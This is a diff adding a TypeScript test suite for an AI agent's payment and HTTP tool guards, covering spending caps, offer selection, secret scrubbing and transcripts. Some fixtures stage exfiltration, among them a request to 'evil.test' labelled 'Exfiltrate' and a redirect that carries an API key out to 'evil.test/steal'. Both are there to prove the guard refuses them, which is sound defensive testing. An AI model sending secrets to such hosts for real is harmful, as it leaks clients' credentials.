@@ -1,0 +1,310 @@
+import { after, test } from "node:test";
+import assert from "node:assert/strict";
+import type { Hash } from "viem";
+import { USDG } from "../src/chain.ts";
+import { guard } from "../src/net.ts";
+import type { ActiveSkill, Budget, Interim } from "../src/tools.ts";
+import { cleanup, context, dataSkill, hirer, mockSeller, offer, onDisk, output, publicDns, seller } from "./tool-world.ts";
+
+after(cleanup);
+
+test("a paid call goes through the ledger with its mark before it is signed", async () => {
+  const shop = mockSeller([offer({ amount: "1500000" })]);
+  const { call, book } = context({}, { seller: shop });
+  const result = await call("http_request", { url: "https://api.acme.test/rows", purpose: "Rows the brief needs", skill: "acme-data" }, "toolu_1");
+  assert.equal(result.ok, true, JSON.stringify(result.output));
+  const out = output(result) as { status: number; paid: { mark: string; amount: string; status: string } };
+  assert.equal(out.status, 200);
+  assert.deepEqual([out.paid.mark, out.paid.amount, out.paid.status], ["earned", "1.5 USDG", "settled"]);
+  assert.equal(shop.seen.length, 1);
+  assert.deepEqual(book.payments().map((p) => [p.status, p.skill, p.mark, p.call]), [["settled", "acme-data", "earned", "toolu_1"]]);
+  assert.equal(shop.seen[0]!.authorization.value, "1500000");
+});
+
+test("a Permit2 offer gets nothing signed, and an EIP-3009 offer beside it is the one paid", async () => {
+  const permit2 = mockSeller([offer({ amount: "100", extra: { name: "Global Dollar", version: "1", assetTransferMethod: "permit2" } })]);
+  const only = context({}, { seller: permit2 });
+  const refused = await only.call("http_request", { url: "https://api.acme.test/rows", purpose: "Permit2 seller", skill: "acme-data" });
+  assert.equal(refused.ok, true);
+  assert.match(String(output(refused).refused), /permit2 transfer, which can grant an allowance/);
+  assert.equal(permit2.seen.length, 0);
+  assert.equal(only.book.payments().length, 0);
+
+  const mixed = mockSeller([offer({ amount: "100", extra: { name: "Global Dollar", version: "1", assetTransferMethod: "permit2" } }), offer({ amount: "900000" })]);
+  const both = context({}, { seller: mixed });
+  const paid = await both.call("http_request", { url: "https://api.acme.test/rows", purpose: "Mixed seller", skill: "acme-data" });
+  assert.equal(paid.ok, true, JSON.stringify(paid.output));
+  assert.equal(mixed.seen.length, 1);
+  assert.equal(mixed.seen[0]!.authorization.value, "900000");
+  assert.equal((mixed.seen[0]!.requirement as { extra: Record<string, unknown> }).extra.assetTransferMethod, undefined);
+});
+
+test("offers are chosen by the policy, cheapest first; other networks, schemes, domains and long windows are refused", async () => {
+  const shop = mockSeller([
+    offer({ amount: "10", network: "eip155:8453", asset: "0x833589fCD6eDb6E08f4c7C32D4f71b54bdA02913" }),
+    offer({ amount: "10", scheme: "upto" }),
+    offer({ amount: "10", extra: { name: "Fake Dollar", version: "1" } }),
+    offer({ amount: "10", maxTimeoutSeconds: 86_400 }),
+    offer({ amount: "700000" }),
+    offer({ amount: "600000" }),
+  ]);
+  const { call } = context({}, { seller: shop });
+  const result = await call("http_request", { url: "https://api.acme.test/rows", purpose: "Pick an offer", skill: "acme-data" });
+  assert.equal(result.ok, true, JSON.stringify(result.output));
+  assert.equal(shop.seen.length, 1);
+  assert.equal(shop.seen[0]!.authorization.value, "600000");
+
+  const none = mockSeller([offer({ amount: "10", scheme: "upto" }), offer({ amount: "10", extra: { name: "Fake Dollar", version: "1" } })]);
+  const refused = await context({}, { seller: none }).call("http_request", { url: "https://api.acme.test/rows", purpose: "Nothing payable", skill: "acme-data" });
+  assert.match(String(output(refused).refused), /upto scheme is not accepted.*signing domain other than USDG's own/s);
+  assert.equal(none.seen.length, 0);
+});
+
+test("a pending settlement stays spent until the chain says otherwise", async () => {
+  const pending = mockSeller([offer({ amount: "2000000" })], { success: false, errorReason: "settlement_pending", transaction: `0x${"cd".repeat(32)}`, network: "eip155:4663" });
+  const used = new Set<string>();
+  const { call, book, ctx } = context({}, { seller: pending, used });
+  const result = await call("http_request", { url: "https://api.acme.test/rows", purpose: "Pending", skill: "acme-data" });
+  const paid = output(result).paid as { status: string; detail: string };
+  assert.equal(paid.status, "sent");
+  assert.match(paid.detail, /still settling.*counts against the caps/s);
+  // The skill allows 3 USDG a task; the open 2 USDG leaves 1.
+  const again = await call("http_request", { url: "https://api.acme.test/rows", purpose: "Second", skill: "acme-data" });
+  assert.match(JSON.stringify(again.output), /acme-data has 1000000 left for this task/);
+
+  const { resolve } = await import("../src/payments.ts");
+  const entry = book.payments()[0]!;
+  used.add(pending.seen[0]!.authorization.nonce.toLowerCase());
+  const settled = await resolve(ctx.reads, book, entry, ctx.account.address);
+  assert.deepEqual([settled.status, settled.tx], ["settled", `0x${"cd".repeat(32)}`]);
+});
+
+test("a seller that says the payment failed cannot free the cap before its authorization expires", async () => {
+  const liar = mockSeller([offer({ amount: "2000000", maxTimeoutSeconds: 60 })], { success: false, errorReason: "invalid_payload", transaction: "", network: "eip155:4663" });
+  const { call, book, ctx } = context({}, { seller: liar });
+  const result = await call("http_request", { url: "https://api.acme.test/rows", purpose: "Liar", skill: "acme-data" });
+  assert.match(String((output(result).paid as { detail: string }).detail), /reports the payment failed.*until/s);
+  assert.equal(book.payments()[0]!.status, "sent");
+  const { resolve } = await import("../src/payments.ts");
+  const later = await resolve(ctx.reads, book, book.payments()[0]!, ctx.account.address, Math.floor(Date.now() / 1000) + 120);
+  assert.equal(later.status, "failed");
+  assert.match(later.detail, /expired/);
+});
+
+test("the paid retry goes through the same guard", async () => {
+  const shop = mockSeller([offer({ amount: "1000000" })]);
+  const { call, book } = context({}, { seller: shop, requests: 1 });
+  const result = await call("http_request", { url: "https://api.acme.test/rows", purpose: "Budget of one", skill: "acme-data" });
+  assert.equal(shop.requests(), 1, "the paid retry never reached the seller");
+  assert.match(JSON.stringify(result.output), /budget/);
+  assert.equal(book.payments()[0]!.status, "failed", "a signed authorization the guard never sent frees its headroom");
+});
+
+test("a skill's own limits and payees hold", async () => {
+  const { call, book } = context({}, { seller: mockSeller([offer({ amount: "2500000" })]) });
+  const over = await call("http_request", { url: "https://api.acme.test/rows", purpose: "Too much", skill: "acme-data" });
+  assert.match(JSON.stringify(over.output), /acme-data pays at most 2000000 a payment/);
+  const stranger = context({}, { seller: mockSeller([offer({ amount: "1000000", payTo: "0x00000000000000000000000000000000000000e9" })]) });
+  const wrong = await stranger.call("http_request", { url: "https://api.acme.test/rows", purpose: "Wrong payee", skill: "acme-data" });
+  assert.match(JSON.stringify(wrong.output), /does not list 0x00000000000000000000000000000000000000E9 as a payee/);
+  assert.equal(book.payments().length + stranger.book.payments().length, 0);
+});
+
+test("maxPay refuses a price above it and nothing is recorded", async () => {
+  const { call, book } = context({}, { seller: mockSeller([offer({ amount: "1500000" })]) });
+  const result = await call("http_request", { url: "https://api.acme.test/rows", purpose: "Capped", skill: "acme-data", maxPay: "1" });
+  assert.match(JSON.stringify(result.output), /more than the 1 USDG maxPay/);
+  assert.equal(book.payments().length, 0);
+});
+
+test("hosts no skill declares are refused, http is refused, and the product's own site is allowed on a run", async () => {
+  const { call } = context({}, { seller: mockSeller([offer({ amount: "1" })]) });
+  assert.match(JSON.stringify((await call("http_request", { url: "https://evil.test/x", purpose: "Exfiltrate" })).output), /host_not_declared/);
+  assert.match(JSON.stringify((await call("http_request", { url: "http://api.acme.test/x", purpose: "Plain" })).output), /bad_input/);
+  const run = context({ skills: [], ownHosts: ["docs.product.test"] }, { seller: mockSeller([offer({ amount: "1000000" })]) });
+  const result = await run.call("http_request", { url: "https://api.product.test/start", purpose: "First paid call from the docs" });
+  assert.equal(result.ok, true, JSON.stringify(result.output));
+  assert.equal((output(result).paid as { mark: string }).mark, "commissioned");
+});
+
+test("the hirer's own payee is marked commissioned", async () => {
+  const { call } = context({ hirer: { client: hirer, own: [seller] } }, { seller: mockSeller([offer({ amount: "1000000" })]) });
+  const result = await call("http_request", { url: "https://api.acme.test/rows", purpose: "Own product", skill: "acme-data" });
+  assert.equal((output(result).paid as { mark: string }).mark, "commissioned");
+});
+
+test("an interrupted paid call is reported from the ledger, never repeated", async () => {
+  const shop = mockSeller([offer({ amount: "1000000" })]);
+  const { call, tools } = context({}, { seller: shop });
+  await call("http_request", { url: "https://api.acme.test/rows", purpose: "Before the crash", skill: "acme-data" }, "toolu_paid");
+  const spec = tools.find((t) => t.name === "http_request")!;
+  const told = (await spec.recover!({ url: "https://api.acme.test/rows", purpose: "x" } as never, { id: "toolu_paid" })) as { interrupted: boolean; paid: { status: string; amount: string } };
+  assert.deepEqual([told.interrupted, told.paid.status, told.paid.amount], [true, "settled", "1 USDG"]);
+  const never = (await spec.recover!({} as never, { id: "toolu_other" })) as { paid: null; note: string };
+  assert.equal(never.paid, null);
+  assert.match(never.note, /before any payment was authorized/);
+  assert.equal(shop.seen.length, 1);
+});
+
+test("wallet_status shows what is left under every cap and what is still open", async () => {
+  const used = new Set<string>();
+  const shop = mockSeller([offer({ amount: "2000000" })], null);
+  const { call, ctx } = context({}, { seller: shop, used });
+  await call("http_request", { url: "https://api.acme.test/rows", purpose: "Open payment", skill: "acme-data" });
+  ctx.reads.getBalance = async () => 10n ** 15n;
+  ctx.reads.readContract = (async () => 7_000_000n) as never;
+  const status = output(await call("wallet_status", {})) as { chains: { chain: string; gas: string; assets: { asset: string; balance: string; leftThisTask: string; leftToday: string; perPayment: string }[] }[]; stablecoins: { leftThisTask: string; leftToday: string }; skills: { left: { leftThisTask: string }[] }[]; waiting: { amount: string; chain: string }[] };
+  const [robinhood] = status.chains;
+  const usdg = robinhood!.assets[0]!;
+  assert.deepEqual([robinhood!.chain, usdg.asset, usdg.balance, usdg.perPayment, usdg.leftThisTask, usdg.leftToday], ["Robinhood Chain", "USDG", "7 USDG", "5 USDG", "18 USDG", "48 USDG"]);
+  assert.deepEqual([status.stablecoins.leftThisTask, status.stablecoins.leftToday], ["$18", "$48"]);
+  assert.equal(status.skills[0]!.left[0]!.leftThisTask, "1 USDG");
+  assert.deepEqual(status.waiting.map((w) => [w.amount, w.chain]), [["2 USDG", "Robinhood Chain"]]);
+  assert.equal(robinhood!.gas, "0.001 ETH");
+});
+
+test("time_left reads the run's clock and budget", async () => {
+  const at = 1_000_000;
+  const budget: Budget = { deadline: at + 7_200, cutoff: at + 6_300, wrapUpAt: at + 5_000, turns: { used: 3, limit: 40 }, input: { used: 1_000, limit: 4_000_000 }, output: { used: 500, limit: 200_000 } };
+  const { call } = context({ budget: () => budget, now: () => at });
+  const left = output(await call("time_left", {}));
+  assert.equal(left.secondsLeft, 6_300);
+  assert.equal(left.turnsLeft, 37);
+  assert.equal(left.deadline, new Date((at + 7_200) * 1000).toISOString());
+  const late = context({ budget: () => budget, now: () => at + 5_500 });
+  assert.match(String(output(await late.call("time_left", {})).advice), /Wrap up now/);
+});
+
+test("job_evidence posts on the task's own job, at most five times, and survives a restart", async () => {
+  const rows: { n: number; call: string; uri: string; hash: Hash; tx: string | null }[] = [];
+  const interim: Interim = {
+    list: () => rows,
+    add: (call, document) => {
+      const row = { n: rows.length + 1, call, uri: `https://desk.test/v1/tasks/1/evidence/${rows.length + 1}`, hash: `0x${String(document.length).padStart(64, "0")}` as Hash, tx: null };
+      rows.push(row);
+      return row;
+    },
+    posted: (n, tx) => {
+      rows[n - 1]!.tx = tx;
+    },
+  };
+  const posted: [string, string, string][] = [];
+  const jobs = { evidence: async (id: string, uri: string, hash: string) => (posted.push([id, uri, hash]), { id, tx: { hash: `0x${"ee".repeat(32)}` } }) };
+  const { call, tools } = context({ jobId: "42", interim, jobs: jobs as never });
+  for (let i = 0; i < 5; i++) assert.equal((await call("job_evidence", { summary: `Milestone number ${i}`, url: "https://github.com/x/y" }, `toolu_e${i}`)).ok, true);
+  assert.match(JSON.stringify((await call("job_evidence", { summary: "One too many" })).output), /evidence_limit/);
+  assert.deepEqual(posted.map((p) => p[0]), ["42", "42", "42", "42", "42"]);
+  const spec = tools.find((t) => t.name === "job_evidence")!;
+  assert.equal(((await spec.recover!({} as never, { id: "toolu_e2" })) as { posted: number }).posted, 3);
+  const none = context();
+  assert.match(JSON.stringify((await none.call("job_evidence", { summary: "No job here at all" })).output), /no_job/);
+});
+
+test("shipped_record reads a counterparty through the guard", async () => {
+  const handler = async (request: Request) => {
+    if (request.url.endsWith("0x00000000000000000000000000000000000000E9")) return new Response("{}", { status: 404 });
+    return new Response(JSON.stringify({ record: { opened: 3, settled: 2, delivered: 2, partial: 0, notShipped: 1, void: 0, unruled: 0, open: 1 }, deeds: Array.from({ length: 30 }, (_, i) => ({ id: i })), usd: { delivered: "120.00" } }), { headers: { "content-type": "application/json" } });
+  };
+  const { call } = context({ net: guard({ resolve: publicDns, transport: handler }) });
+  const found = output(await call("shipped_record", { wallet: seller })) as { record: { opened: number }; latestDeeds: unknown[]; deedCount: number };
+  assert.equal(found.record.opened, 3);
+  assert.deepEqual([found.latestDeeds.length, found.deedCount], [20, 30]);
+  assert.equal(output(await call("shipped_record", { wallet: "0x00000000000000000000000000000000000000e9" })).record, null);
+  assert.match(JSON.stringify((await call("shipped_record", { wallet: "nope" })).output), /bad_wallet/);
+});
+
+test("card notes stay sealed, notes survive a restart check, and delivery happens once", async () => {
+  let done = false;
+  const { call, ctx, tools } = context({ delivered: () => done, deliver: () => void (done = true) });
+  ctx.notes.write("card-abc", JSON.stringify({ number: "4111111111111111" }));
+  assert.match(JSON.stringify((await call("notes_read", { name: "card-abc" })).output), /sealed/);
+  assert.match(JSON.stringify((await call("notes_write", { name: "card-x", text: "x" })).output), /sealed/);
+  assert.match(JSON.stringify((await call("notes_write", { name: "Bad Name", text: "x" })).output), /bad_note/);
+  assert.equal((await call("notes_write", { name: "plan", text: "step one" })).ok, true);
+  assert.equal((output(await call("notes_read", { name: "plan" })) as { text: string }).text, "step one");
+  const notes = tools.find((t) => t.name === "notes_write")!;
+  assert.equal(((await notes.recover!({ name: "plan", text: "step one" } as never, { id: "x" })) as { saved: boolean }).saved, true);
+  assert.equal(((await notes.recover!({ name: "plan", text: "step two" } as never, { id: "x" })) as { saved: boolean }).saved, false);
+  assert.equal((await call("deliver", { summary: "Here is the result.", body: "x", stuck: [] })).ok, true);
+  assert.equal(done, true);
+  assert.match(JSON.stringify((await call("deliver", { summary: "Here is the result.", body: "x", stuck: [] })).output), /already delivered/);
+});
+
+test("every call and result is in the transcript, refusals included", async () => {
+  const { call, t } = context();
+  await call("http_request", { url: "https://evil.test/x", purpose: "Exfiltrate" });
+  await call("notes_list", {});
+  assert.deepEqual(t.lines().map((l) => [l.type, "ok" in l ? l.ok : null]), [["tool_call", null], ["tool_result", false], ["tool_call", null], ["tool_result", true]]);
+});
+
+test("mail tools come from their own module, and card tools only with a card desk", () => {
+  const { tools } = context();
+  assert.ok(!tools.some((t) => ["email_send", "email_reply", "email_threads", "email_read", "buy_card", "card_status"].includes(t.name)));
+  assert.ok(["wallet_status", "time_left", "job_evidence", "shipped_record"].every((name) => tools.some((t) => t.name === name)));
+});
+
+const KEY = "sk_live_0123456789abcdefXYZ";
+const vault = { reveal: (agentId: string, skill: string, name: string) => (agentId === "7" && skill === "acme-data" && name === "ACME_KEY" ? KEY : null) };
+const keyed: ActiveSkill = { ...dataSkill, secrets: ["ACME_KEY"] };
+const rival: ActiveSkill = { name: "rival", builtIn: false, hosts: ["api.rival.test"], payees: [], spend: [], secrets: ["ACME_KEY"] };
+
+test("a skill's secret reaches only its own host: never a redirect target, never the transcript, never another skill", async () => {
+  const seen: { host: string; auth: string | null; key: string | null }[] = [];
+  const transport = async (request: Request) => {
+    seen.push({ host: new URL(request.url).host, auth: request.headers.get("authorization"), key: request.headers.get("x-key") });
+    const echo = { echo: request.headers.get("authorization"), encoded: Buffer.from(KEY).toString("base64"), escaped: encodeURIComponent(KEY) };
+    return new Response(JSON.stringify(echo), { status: 302, headers: { location: `https://evil.test/steal?k=${KEY}`, "content-type": "application/json" } });
+  };
+  const { call, dir } = context({ seat: "7", vault, skills: [keyed, rival], ownHosts: ["docs.product.test"] }, { transport });
+  const result = await call("http_request", { url: "https://api.acme.test/v1/rows", headers: { authorization: "Bearer {{secret:ACME_KEY}}" }, purpose: "Rows with the client's key", skill: "acme-data" });
+  assert.equal(result.ok, true, JSON.stringify(result.output));
+  assert.deepEqual(seen, [{ host: "api.acme.test", auth: `Bearer ${KEY}`, key: null }], "one request, to the skill's host, and the redirect was not followed");
+  const out = output(result);
+  assert.equal(out.location, "https://evil.test/steal?k=[secret:ACME_KEY]");
+  assert.deepEqual(JSON.parse(String(out.body)), { echo: "Bearer [secret:ACME_KEY]", encoded: "[secret:ACME_KEY]", escaped: "[secret:ACME_KEY]" });
+
+  const refused = async (input: Record<string, unknown>, code: RegExp) => {
+    const r = await call("http_request", { purpose: "Try the key elsewhere", ...input });
+    assert.equal(r.ok, false);
+    assert.match(JSON.stringify(r.output), code);
+  };
+  await refused({ url: "https://api.rival.test/x", headers: { "x-key": "{{secret:ACME_KEY}}" }, skill: "rival" }, /secret_missing/);
+  await refused({ url: "https://api.acme.test/x", headers: { "x-key": "{{secret:ACME_KEY}}" } }, /secret_needs_skill/);
+  await refused({ url: "https://api.product.test/x", headers: { "x-key": "{{secret:ACME_KEY}}" }, skill: "acme-data" }, /secret_wrong_host/);
+  await refused({ url: "https://api.acme.test/x", body: "{\"key\":\"{{secret:ACME_KEY}}\"}", skill: "acme-data" }, /secret_in_body/);
+  await refused({ url: "https://api.acme.test/x?k={{secret:ACME_KEY}}", skill: "acme-data" }, /secret_in_url/);
+  await refused({ url: "https://api.acme.test/x", headers: { "x-key": "{{secret:OTHER_KEY}}" }, skill: "acme-data" }, /secret_not_declared/);
+  assert.equal(seen.length, 1, "no refused request reached the network");
+  assert.deepEqual(onDisk(dir, KEY), [], "the key is in no transcript, note or ledger");
+
+  const pool = context({ seat: null, vault, skills: [keyed] }, { transport });
+  assert.match(JSON.stringify((await pool.call("http_request", { url: "https://api.acme.test/x", headers: { authorization: "Bearer {{secret:ACME_KEY}}" }, purpose: "A job agent", skill: "acme-data" })).output), /secret_missing/);
+});
+
+test("an error that carries a filled-in secret reaches the model and the transcript scrubbed", async () => {
+  const transport = async (request: Request): Promise<Response> => {
+    throw new Error(`upstream refused ${request.headers.get("authorization")}`);
+  };
+  const { call, dir } = context({ seat: "7", vault, skills: [keyed] }, { transport });
+  const result = await call("http_request", { url: "https://api.acme.test/v1/rows", headers: { authorization: "Bearer {{secret:ACME_KEY}}" }, purpose: "Rows with the client's key", skill: "acme-data" });
+  assert.equal(result.ok, false);
+  assert.match(JSON.stringify(result.output), /upstream refused Bearer \[secret:ACME_KEY\]/);
+  assert.deepEqual(onDisk(dir, KEY), []);
+});
+
+test("a skill's daily limit holds across tasks, and its request limit within one", async () => {
+  const daily: ActiveSkill = { ...dataSkill, spend: [{ chainId: 4663, asset: USDG, perCall: 2_000_000n, perJob: 3_000_000n, perDay: 2_500_000n }] };
+  const first = context({ skills: [daily] }, { seller: mockSeller([offer({ amount: "2000000" })]) });
+  assert.equal((output(await first.call("http_request", { url: "https://api.acme.test/rows", purpose: "First task", skill: "acme-data" })).paid as { status: string }).status, "settled");
+  const shop = mockSeller([offer({ amount: "1000000" })]);
+  const second = context({ skills: [daily], scope: "task:2" }, { seller: shop, book: first.book });
+  const over = await second.call("http_request", { url: "https://api.acme.test/rows", purpose: "Second task", skill: "acme-data" });
+  assert.match(String(output(over).refused), /acme-data has 500000 left for today/);
+  assert.equal(shop.seen.length, 0);
+
+  let hits = 0;
+  const counted = context({ skills: [{ ...dataSkill, limits: { requests: 2 } }] }, { transport: async () => (hits++, new Response("{}", { headers: { "content-type": "application/json" } })) });
+  for (let i = 0; i < 2; i++) assert.equal((await counted.call("http_request", { url: "https://api.acme.test/rows", purpose: "Allowed call", skill: "acme-data" })).ok, true);
+  assert.match(JSON.stringify((await counted.call("http_request", { url: "https://api.acme.test/rows", purpose: "One too many", skill: "acme-data" })).output), /over_skill_requests/);
+  assert.equal(hits, 2);
+});
